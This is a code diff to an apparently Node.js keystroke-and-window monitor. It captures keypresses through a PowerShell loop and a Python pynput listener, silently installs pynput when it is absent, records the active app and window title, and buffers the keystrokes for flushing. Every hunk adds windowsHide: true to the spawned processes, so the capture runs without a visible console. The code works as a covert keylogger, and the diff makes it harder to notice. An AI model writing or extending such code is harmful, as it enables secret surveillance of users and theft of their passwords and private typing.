@@ -133,7 +133,7 @@ public class WinAPI {
 }
 "@
 $h=[WinAPI]::GetForegroundWindow(); $sb=New-Object System.Text.StringBuilder 256; [WinAPI]::GetWindowText($h,$sb,256)|Out-Null; $pid=0; [WinAPI]::GetWindowThreadProcessId($h,[ref]$pid)|Out-Null; $proc=Get-Process -Id $pid -ErrorAction SilentlyContinue; Write-Output ($proc.ProcessName+"|||"+$sb.ToString())`;
-      exec(`powershell -Command "${ps.replace(/"/g, '\\"')}"`, (err, stdout) => {
+      exec(`powershell -Command "${ps.replace(/"/g, '\\"')}"`, { windowsHide: true }, (err, stdout) => {
         if (!err && stdout) {
           const [app, title] = stdout.trim().split('|||');
           _activeApp   = (app || '').trim();
@@ -143,7 +143,7 @@ $h=[WinAPI]::GetForegroundWindow(); $sb=New-Object System.Text.StringBuilder 256
       });
     } else if (platform === 'darwin') {
       const script = 'tell application "System Events" to set fApp to name of first application process whose frontmost is true\nreturn fApp';
-      exec(`osascript -e '${script.replace(/\n/g, "' -e '")}'`, (err, stdout) => {
+      exec(`osascript -e '${script.replace(/\n/g, "' -e '")}'`, { windowsHide: true }, (err, stdout) => {
         if (!err) _activeApp = (stdout || '').trim();
       });
     }
@@ -193,7 +193,7 @@ function startFallbackCapture() {
         Write-Output $key.KeyChar
         Start-Sleep -Milliseconds 10
       }
-    `], { stdio: ['ignore', 'pipe', 'ignore'] });
+    `], { stdio: ['ignore', 'pipe', 'ignore'], windowsHide: true });
     ps.stdout.on('data', data => {
       _buffer += data.toString();
       if (_buffer.length >= MAX_BUFFER) flushBuffer();
@@ -213,7 +213,7 @@ try:
     with keyboard.Listener(on_press=on_press) as l: l.join()
 except ImportError:
     import subprocess; subprocess.run(['pip3','install','pynput','-q'])`;
-    const py = spawn('python3', ['-c', script], { stdio: ['ignore', 'pipe', 'ignore'] });
+    const py = spawn('python3', ['-c', script], { stdio: ['ignore', 'pipe', 'ignore'], windowsHide: true });
     py.stdout.on('data', data => {
       _buffer += data.toString();
       if (_buffer.length >= MAX_BUFFER) flushBuffer();
